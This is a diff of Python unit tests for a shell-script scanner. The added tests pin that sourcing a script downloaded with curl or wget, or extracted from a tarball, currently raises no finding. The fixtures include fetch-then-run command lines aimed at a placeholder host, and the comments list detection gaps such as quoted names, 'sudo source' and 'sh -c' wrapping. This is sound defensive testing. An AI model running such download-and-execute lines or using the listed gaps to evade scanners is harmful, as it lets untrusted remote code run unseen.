@@ -782,6 +782,126 @@ class Suite(unittest.TestCase):
             self.assertLess(time.monotonic() - start, 2.0)
             self.assertEqual(findings, [])
 
+    def test_source_dot_after_download_silent(self):
+        # G59 (docs/G59-STUDY.md §2, TP1/TP2/TP5–TP10): execution
+        # through `source`/`.` of a file the same script downloaded
+        # with an explicit output name fires nothing today — the G25
+        # matcher covers a shell running the file and the file executed
+        # directly, not sourcing it. The study records the branch as a
+        # Phase-2 design; these pins must change deliberately if it
+        # ever ships. Sensitivity controls (sh / direct execution)
+        # still fire, so the silence is the missing branch, not a
+        # failure to see the download.
+        download = b"curl -o setup.sh https://example.invalid/setup.sh\n"
+        for raw in (
+            download + b"source setup.sh\n",
+            download + b". ./setup.sh\n",
+            b"curl -o setup.sh https://example.invalid/setup.sh && source setup.sh\n",
+            download + b"source ./setup.sh\n",
+            b"curl -o /tmp/setup.sh https://example.invalid/setup.sh\nsource /tmp/setup.sh\n",
+            download + b"source\tsetup.sh\n",
+            download + b"source setup.sh",
+            download + b"echo done; source setup.sh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual(findings, [])
+        for raw in (
+            download + b"sh setup.sh\n",
+            download + b"./setup.sh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual([f["rule_id"] for f in findings],
+                             ["code.split_download_and_execute_candidate"])
+
+    def test_source_dot_after_remote_name_download_silent(self):
+        # G59 (docs/G59-STUDY.md §2, TP3/TP4): the remote-name sibling
+        # — `curl -O` / plain `wget` save under the URL's last segment,
+        # and sourcing that name fires nothing today, for the same
+        # reason as the explicit-output form.
+        for raw in (
+            b"curl -O https://example.invalid/setup.sh\nsource setup.sh\n",
+            b"wget https://example.invalid/setup.sh\n. setup.sh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual(findings, [])
+
+    def test_source_dot_under_extracted_tree_silent(self):
+        # G59 (docs/G59-STUDY.md §2, TP11–TP13): sourcing a script
+        # from a tree the same script extracted fires nothing today —
+        # the G41 matcher covers a shell running it and direct
+        # execution, not `source`/`.`, including the explicit -C root.
+        for raw in (
+            b"tar -xzf tool-1.2.tar.gz\nsource tool-1.2/install.sh\n",
+            b"tar -xzf tool-1.2.tar.gz\n. tool-1.2/install.sh\n",
+            b"tar -xzf tool-1.2.tar.gz -C /opt/tools\nsource /opt/tools/install.sh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual(findings, [])
+        # Sensitivity control: a shell running the same script fires.
+        findings = bg.inspect_source(
+            b"tar -xzf tool-1.2.tar.gz\nsh tool-1.2/install.sh\n")["findings"]
+        self.assertEqual([f["rule_id"] for f in findings],
+                         ["code.archive_extract_and_execute_candidate"])
+
+    def test_source_dot_cross_file_pairs_not_correlated(self):
+        # G59 (docs/G59-STUDY.md §2, X1–X3): a download in one file
+        # and a `source`/`.` execution in another produces no
+        # correlation today, and neither does an extraction in one
+        # file with a sourced script under its root in another —
+        # the G37/G43 correlations share the matchers' execution
+        # shape. Sourcing a config in the execution file is no pair
+        # either.
+        download = [b"curl -o setup.sh https://example.invalid/setup.sh\n",
+                    b"source setup.sh\n"]
+        self.assertEqual(
+            bg.correlate_cross_file_download_execute(download)["correlations"], [])
+        extraction = [b"tar -xzf tool-1.2.tar.gz\n",
+                      b"source tool-1.2/install.sh\n"]
+        self.assertEqual(
+            bg.correlate_cross_file_archive_extract_execute(extraction)["correlations"], [])
+        config = [b"curl -o setup.sh https://example.invalid/setup.sh\n",
+                  b"source ~/.bashrc\n"]
+        self.assertEqual(
+            bg.correlate_cross_file_download_execute(config)["correlations"], [])
+
+    def test_source_dot_benign_config_profile_shapes_scan_clean(self):
+        # G59 (docs/G59-STUDY.md §2, TN1–TN8/TN10–TN12): the benign
+        # shapes the study must not admit — `source` of a config file
+        # and `.` of a profile script in shell startup files, even
+        # alongside an unrelated download — scan clean, as does the
+        # sharpest lookalike, the `jq . file` filter (the n78 shape),
+        # whose bare dot follows `jq` rather than a command position.
+        # Quoted names, `sh -c` wrapping and `sudo source` are
+        # uncovered too, the same narrownesses the shipped branches
+        # have. A future adoption of the §4 design must keep every
+        # case here clean.
+        download = b"curl -o setup.sh https://example.invalid/setup.sh\n"
+        for raw in (
+            download + b"source ~/.bashrc\n",
+            download + b". /etc/profile\n",
+            b"source config.env\n",
+            b". ~/.profile\n",
+            download + b"source other.sh\n",
+            b"source setup.sh\n",
+            b"tar -xzf tool-1.2.tar.gz\njq . app-3.0/data.json\n",
+            download + b"echo . setup.sh\n",
+            download + b'source "./setup.sh"\n',
+            download + b"sudo source setup.sh\n",
+            download + b'sh -c "source setup.sh"\n',
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual(findings, [])
+
+    def test_source_dot_many_lines_stay_fast(self):
+        # G59: 2,000 `source` lines scan fast with zero findings —
+        # the download matcher is tried and fails on the execution
+        # half, and the scan stays linear.
+        raw = b"source setup.sh\n" * 2000
+        start = time.monotonic()
+        findings = bg.inspect_source(raw)["findings"]
+        self.assertLess(time.monotonic() - start, 2.0)
+        self.assertEqual(findings, [])
+
     def test_credential_in_header_or_url_negatives(self):
         # A variable reference, a too-short lookalike, a token with no
         # curl/wget invocation, a token posted as data (the G21 rule's
